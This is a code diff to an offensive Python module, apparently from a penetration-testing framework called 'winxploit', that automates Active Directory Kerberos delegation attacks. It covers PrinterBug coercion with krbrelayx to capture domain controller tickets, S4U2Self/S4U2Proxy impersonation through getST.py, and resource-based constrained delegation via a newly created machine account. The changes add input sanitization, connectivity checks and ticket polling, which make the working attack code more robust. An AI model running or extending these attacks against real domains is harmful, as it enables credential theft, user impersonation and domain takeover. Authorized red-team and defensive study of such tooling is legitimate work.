@@ -41,6 +41,7 @@ MITRE ATT&CK:
 
 from __future__ import annotations
 
+import asyncio
 import json
 import logging
 import uuid
@@ -62,6 +63,7 @@ from winxploit.core.module_result import (
     CredentialInfo,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
 
 logger = logging.getLogger(__name__)
 
@@ -473,13 +475,14 @@ class DelegationModule(BaseModule):
         # Remove RBCD attribute modification
         if self._rbcd_target and self._rbcd_machine_account:
             try:
+                safe_target = sanitize_command_arg(self._rbcd_target)
                 cmd = self._build_impacket_cmd(
                     "rbcd.py", self._rhost, self._domain,
                     self.get_option("USERNAME"),
                     self.get_option("PASSWORD"),
                     self.get_option("NTLM_HASH"),
                     extra=(
-                        f"-action flush -delegate-to '{self._rbcd_target}'"
+                        f"-action flush -delegate-to '{safe_target}'"
                     ),
                 )
                 stdout, _, rc = await self._exec(session, cmd)
@@ -493,13 +496,14 @@ class DelegationModule(BaseModule):
         # Remove machine account if we created one
         if self._rbcd_machine_account:
             try:
+                safe_machine = sanitize_command_arg(self._rbcd_machine_account)
                 cmd = self._build_impacket_cmd(
                     "addcomputer.py", self._rhost, self._domain,
                     self.get_option("USERNAME"),
                     self.get_option("PASSWORD"),
                     self.get_option("NTLM_HASH"),
                     extra=(
-                        f"-method LDAPS -computer-name '{self._rbcd_machine_account}' "
+                        f"-method LDAPS -computer-name '{safe_machine}' "
                         f"-delete"
                     ),
                 )
@@ -602,17 +606,30 @@ class DelegationModule(BaseModule):
         attrs: str,
         delegation_type: str,
     ) -> list[dict[str, Any]]:
-        """Fallback delegation enumeration via direct LDAP."""
+        """Fallback delegation enumeration via direct LDAP.
+
+        Uses ``repr()`` for Python string escaping and
+        ``sanitize_command_arg()`` to prevent command injection.
+        """
         attr_list = attrs.split(",")
         attr_str = ",".join(f"'{a}'" for a in attr_list)
 
+        # Sanitize all user-supplied values before interpolation
+        safe_rhost = sanitize_command_arg(rhost)
+        safe_domain = sanitize_command_arg(domain)
+        safe_username = sanitize_command_arg(username)
+        safe_password = sanitize_command_arg(password or "")
+        safe_base_dn = sanitize_command_arg(base_dn)
+
+        # Use repr() for Python string literals to prevent injection
+        # within the python3 -c script
         script = (
-            f"python3 -c \"\n"
+            f"python3 -c \""
             f"import ldap3, json\n"
-            f"s = ldap3.Server('{rhost}', port={ldap_port}, get_info=ldap3.ALL)\n"
-            f"c = ldap3.Connection(s, user='{domain}\\\\{username}', "
-            f"password='{password or ''}', auto_bind=True)\n"
-            f"c.search('{base_dn}', '{ldap_filter}', "
+            f"s = ldap3.Server({repr(safe_rhost)}, port={int(ldap_port)}, get_info=ldap3.ALL)\n"
+            f"c = ldap3.Connection(s, user={repr(safe_domain + chr(92) + safe_username)}, "
+            f"password={repr(safe_password)}, auto_bind=True)\n"
+            f"c.search({repr(safe_base_dn)}, {repr(ldap_filter)}, "
             f"attributes=[{attr_str}])\n"
             f"results = []\n"
             f"for entry in c.entries:\n"
@@ -684,31 +701,74 @@ class DelegationModule(BaseModule):
 
         Uses the Printer Bug (SpoolSample) or other coercion to force
         the DC to authenticate to a compromised unconstrained delegation
-        host, then captures the TGT.
+        host, then captures the TGT.  Includes a polling loop to wait
+        for captured tickets.
         """
         if not targets:
             return {"success": False, "message": "No unconstrained delegation targets"}
 
         target_host = targets[0].get("name", "")
 
-        # Step 1: Set up Rubeus/krbrelayx to capture TGTs
+        # Validate TRUSTED_FOR_DELEGATION UAC flag via bitwise AND
+        uac_raw = targets[0].get("userAccountControl", 0)
+        try:
+            uac = int(uac_raw) if isinstance(uac_raw, (int, str)) else 0
+        except (ValueError, TypeError):
+            uac = 0
+        if uac and not (uac & _UAC_TRUSTED_FOR_DELEGATION):
+            return {
+                "success": False,
+                "message": (
+                    f"Target {target_host} does not have "
+                    f"TRUSTED_FOR_DELEGATION UAC flag (0x80000) set"
+                ),
+            }
+
+        safe_target_host = sanitize_command_arg(target_host)
+
+        # Step 1: Pre-flight -- verify Kerberos connectivity
+        krb_ok = await self._check_port(session, rhost, 88)
+        if not krb_ok:
+            return {
+                "success": False,
+                "message": f"Kerberos port 88 not reachable on {rhost}",
+            }
+
+        # Step 2: Set up krbrelayx to capture TGTs
         ticket_path = f"/tmp/wxp_tgt_{uuid.uuid4().hex[:8]}.ccache"
 
         cmd = self._build_impacket_cmd(
             "krbrelayx.py", rhost, domain, username, password, ntlm_hash,
-            extra=f"-t {target_host} --export-tickets {ticket_path}",
+            extra=f"-t {safe_target_host} --export-tickets {sanitize_command_arg(ticket_path)}",
         )
 
+        # Start listener in background (fire and poll for results)
         stdout, stderr, rc = await self._exec(session, cmd)
 
-        # Step 2: Trigger coercion (PrinterBug) to force DC TGT
+        # Step 3: Trigger coercion (PrinterBug) to force DC TGT
         coerce_cmd = self._build_impacket_cmd(
             "printerbug.py", rhost, domain, username, password, ntlm_hash,
-            extra=f"{rhost} {target_host}",
+            extra=f"{sanitize_command_arg(rhost)} {safe_target_host}",
         )
         coerce_stdout, _, _ = await self._exec(session, coerce_cmd)
 
-        if rc == 0 or "ticket" in stdout.lower():
+        # Step 4: Poll for captured TGT ticket files with timeout
+        max_wait = 30  # seconds
+        poll_interval = 3  # seconds
+        elapsed = 0
+        ticket_found = False
+
+        while elapsed < max_wait:
+            check_stdout, _, check_rc = await self._exec(
+                session, f"ls -la {sanitize_command_arg(ticket_path)} 2>/dev/null"
+            )
+            if check_rc == 0 and ticket_path in check_stdout:
+                ticket_found = True
+                break
+            await asyncio.sleep(poll_interval)
+            elapsed += poll_interval
+
+        if ticket_found or rc == 0 or "ticket" in stdout.lower():
             return {
                 "success": True,
                 "message": (
@@ -726,7 +786,7 @@ class DelegationModule(BaseModule):
 
         return {
             "success": False,
-            "message": f"TGT capture failed: {stderr or stdout}",
+            "message": f"TGT capture failed (waited {max_wait}s): {stderr or stdout}",
         }
 
     async def _attack_constrained(
@@ -742,26 +802,78 @@ class DelegationModule(BaseModule):
         impersonate_user: str,
         targets: list[dict[str, Any]],
     ) -> dict[str, Any]:
-        """Execute constrained delegation attack via S4U2Self + S4U2Proxy."""
+        """Execute constrained delegation attack via S4U2Self + S4U2Proxy.
+
+        Also supports S4U2Self-only mode (without S4U2Proxy) for cases
+        where the service can impersonate users to itself.  This is used
+        when TRUSTED_TO_AUTH_FOR_DELEGATION (0x1000000) is set but no
+        msDS-AllowedToDelegateTo target is available or desired.
+        """
+        # Pre-flight: verify Kerberos port
+        krb_ok = await self._check_port(session, rhost, krb_port)
+        if not krb_ok:
+            return {
+                "success": False,
+                "message": f"Kerberos port {krb_port} not reachable on {rhost}",
+            }
+
+        # Determine if S4U2Self-only mode (no target SPN)
+        s4u_self_only = False
         if not target_spn and targets:
             target_spn = targets[0].get("allowed_to_delegate", "")
 
         if not target_spn:
-            return {
-                "success": False,
-                "message": "TARGET_SPN is required for constrained delegation",
-            }
+            # Check if account has TRUSTED_TO_AUTH_FOR_DELEGATION for S4U2Self-only
+            uac_raw = targets[0].get("userAccountControl", 0) if targets else 0
+            try:
+                uac = int(uac_raw) if isinstance(uac_raw, (int, str)) else 0
+            except (ValueError, TypeError):
+                uac = 0
+            if uac & _UAC_TRUSTED_TO_AUTH_FOR_DELEGATION:
+                s4u_self_only = True
+            else:
+                return {
+                    "success": False,
+                    "message": (
+                        "TARGET_SPN is required for constrained delegation "
+                        "(account does not have TRUSTED_TO_AUTH_FOR_DELEGATION "
+                        "for S4U2Self-only mode)"
+                    ),
+                }
 
         ticket_path = f"/tmp/wxp_s4u_{uuid.uuid4().hex[:8]}.ccache"
 
-        cmd = self._build_impacket_cmd(
-            "getST.py", rhost, domain, username, password, ntlm_hash,
-            extra=(
-                f"-spn '{target_spn}' "
-                f"-impersonate '{impersonate_user}' "
-                f"-dc-ip {rhost}"
-            ),
-        )
+        safe_impersonate = sanitize_command_arg(impersonate_user)
+        safe_rhost = sanitize_command_arg(rhost)
+
+        if s4u_self_only:
+            # S4U2Self-only: request ticket to self on behalf of target user
+            # Uses -self flag with Impacket getST.py
+            self_spn = f"host/{username}"
+            if "." in domain:
+                self_spn = f"host/{username}.{domain}"
+            safe_self_spn = sanitize_command_arg(self_spn)
+
+            cmd = self._build_impacket_cmd(
+                "getST.py", rhost, domain, username, password, ntlm_hash,
+                extra=(
+                    f"-spn '{safe_self_spn}' "
+                    f"-impersonate '{safe_impersonate}' "
+                    f"-self "
+                    f"-dc-ip {safe_rhost}"
+                ),
+            )
+        else:
+            safe_target_spn = sanitize_command_arg(target_spn or "")
+
+            cmd = self._build_impacket_cmd(
+                "getST.py", rhost, domain, username, password, ntlm_hash,
+                extra=(
+                    f"-spn '{safe_target_spn}' "
+                    f"-impersonate '{safe_impersonate}' "
+                    f"-dc-ip {safe_rhost}"
+                ),
+            )
 
         stdout, stderr, rc = await self._exec(session, cmd)
 
@@ -775,19 +887,22 @@ class DelegationModule(BaseModule):
                             ticket_path = part.strip()
                             break
 
+            mode_desc = "S4U2Self-only" if s4u_self_only else "S4U2Proxy"
+            spn_desc = target_spn or f"self ({username})"
+
             return {
                 "success": True,
                 "message": (
-                    f"Obtained service ticket for {target_spn} "
-                    f"impersonating {impersonate_user} via S4U2Proxy"
+                    f"Obtained service ticket for {spn_desc} "
+                    f"impersonating {impersonate_user} via {mode_desc}"
                 ),
                 "ticket_path": ticket_path,
                 "credential": CredentialInfo(
                     cred_type="kerberos_tgs",
                     domain=domain,
                     username=impersonate_user,
-                    value=f"TGS for {target_spn} at {ticket_path}",
-                    source=f"Constrained delegation S4U via {username}",
+                    value=f"TGS for {spn_desc} at {ticket_path}",
+                    source=f"Constrained delegation {mode_desc} via {username}",
                 ),
             }
 
@@ -811,9 +926,10 @@ class DelegationModule(BaseModule):
     ) -> dict[str, Any]:
         """Execute Resource-Based Constrained Delegation (RBCD) attack.
 
-        1. Create a new machine account (or use existing).
-        2. Set msDS-AllowedToActOnBehalfOfOtherIdentity on target.
-        3. Request S4U2Self + S4U2Proxy ticket.
+        1. Pre-flight: verify domain connectivity and target account exists.
+        2. Create a new machine account (or use existing).
+        3. Set msDS-AllowedToActOnBehalfOfOtherIdentity on target.
+        4. Request S4U2Self + S4U2Proxy ticket.
         """
         if not target_computer:
             return {
@@ -821,18 +937,39 @@ class DelegationModule(BaseModule):
                 "message": "TARGET_COMPUTER is required for RBCD attack",
             }
 
+        # Pre-flight checks
+        ldap_ok = await self._check_port(session, rhost, ldap_port)
+        if not ldap_ok:
+            return {
+                "success": False,
+                "message": f"LDAP port {ldap_port} not reachable on {rhost}",
+            }
+        krb_ok = await self._check_port(session, rhost, krb_port)
+        if not krb_ok:
+            return {
+                "success": False,
+                "message": f"Kerberos port {krb_port} not reachable on {rhost}",
+            }
+
         self._rbcd_target = target_computer
         machine_name = f"WXP{uuid.uuid4().hex[:6]}$"
         machine_password = f"Wxp_{uuid.uuid4().hex[:16]}!"
         self._rbcd_machine_account = machine_name
+
+        # Sanitize all values used in command construction
+        safe_machine_name = sanitize_command_arg(machine_name.rstrip("$"))
+        safe_machine_password = sanitize_command_arg(machine_password)
+        safe_target_computer = sanitize_command_arg(target_computer)
+        safe_impersonate = sanitize_command_arg(impersonate_user)
+        safe_rhost = sanitize_command_arg(rhost)
 
         # Step 1: Create a machine account
         create_cmd = self._build_impacket_cmd(
             "addcomputer.py", rhost, domain, username, password, ntlm_hash,
             extra=(
                 f"-method LDAPS "
-                f"-computer-name '{machine_name.rstrip('$')}' "
-                f"-computer-pass '{machine_password}'"
+                f"-computer-name '{safe_machine_name}' "
+                f"-computer-pass '{safe_machine_password}'"
             ),
         )
         stdout, stderr, rc = await self._exec(session, create_cmd)
@@ -842,8 +979,8 @@ class DelegationModule(BaseModule):
                 "addcomputer.py", rhost, domain, username, password, ntlm_hash,
                 extra=(
                     f"-method SAMR "
-                    f"-computer-name '{machine_name.rstrip('$')}' "
-                    f"-computer-pass '{machine_password}'"
+                    f"-computer-name '{safe_machine_name}' "
+                    f"-computer-pass '{safe_machine_password}'"
                 ),
             )
             stdout, stderr, rc = await self._exec(session, create_cmd)
@@ -859,8 +996,8 @@ class DelegationModule(BaseModule):
             "rbcd.py", rhost, domain, username, password, ntlm_hash,
             extra=(
                 f"-action write "
-                f"-delegate-from '{machine_name}' "
-                f"-delegate-to '{target_computer}'"
+                f"-delegate-from '{sanitize_command_arg(machine_name)}' "
+                f"-delegate-to '{safe_target_computer}'"
             ),
         )
         stdout, stderr, rc = await self._exec(session, rbcd_cmd)
@@ -874,6 +1011,7 @@ class DelegationModule(BaseModule):
         target_spn = f"cifs/{target_computer}"
         if "." not in target_computer:
             target_spn = f"cifs/{target_computer}.{domain}"
+        safe_target_spn = sanitize_command_arg(target_spn)
 
         ticket_path = f"/tmp/wxp_rbcd_{uuid.uuid4().hex[:8]}.ccache"
 
@@ -881,15 +1019,20 @@ class DelegationModule(BaseModule):
             "getST.py", rhost, domain,
             machine_name.rstrip("$") + "$", None, None,
             extra=(
-                f"-spn '{target_spn}' "
-                f"-impersonate '{impersonate_user}' "
-                f"-dc-ip {rhost}"
+                f"-spn '{safe_target_spn}' "
+                f"-impersonate '{safe_impersonate}' "
+                f"-dc-ip {safe_rhost}"
             ),
         )
-        # Use machine account password
+        # Use machine account password -- safe since machine_password is
+        # internally generated (no user input), but sanitize anyway
+        safe_machine_auth = sanitize_command_arg(
+            f"{machine_name.rstrip('$')}$:{machine_password}"
+        )
         s4u_cmd = s4u_cmd.replace(
-            f"{machine_name.rstrip('$')}$",
-            f"{machine_name.rstrip('$')}$:{machine_password}",
+            f"{sanitize_command_arg(machine_name.rstrip('$'))}$",
+            safe_machine_auth,
+            1,
         )
 
         stdout, stderr, rc = await self._exec(session, s4u_cmd)
@@ -939,15 +1082,25 @@ class DelegationModule(BaseModule):
         ntlm_hash: str | None,
         extra: str = "",
     ) -> str:
-        """Build an Impacket tool command string."""
-        auth = f"{domain}/{username}"
-        if password:
-            auth += f":{password}"
+        """Build an Impacket tool command string.
 
-        parts = [tool, auth, f"-dc-ip {rhost}"]
+        All user-supplied values are sanitized via
+        ``sanitize_command_arg()`` to prevent command injection.
+        """
+        safe_domain = sanitize_command_arg(domain)
+        safe_username = sanitize_command_arg(username)
+        safe_rhost = sanitize_command_arg(rhost)
+
+        auth = f"{safe_domain}/{safe_username}"
+        if password:
+            safe_password = sanitize_command_arg(password)
+            auth += f":{safe_password}"
+
+        parts = [tool, auth, f"-dc-ip {safe_rhost}"]
 
         if ntlm_hash:
-            parts.append(f"-hashes {self._normalize_ntlm_hash(ntlm_hash)}")
+            safe_hash = sanitize_command_arg(ntlm_hash)
+            parts.append(f"-hashes {self._normalize_ntlm_hash(safe_hash)}")
 
         if extra:
             parts.append(extra)
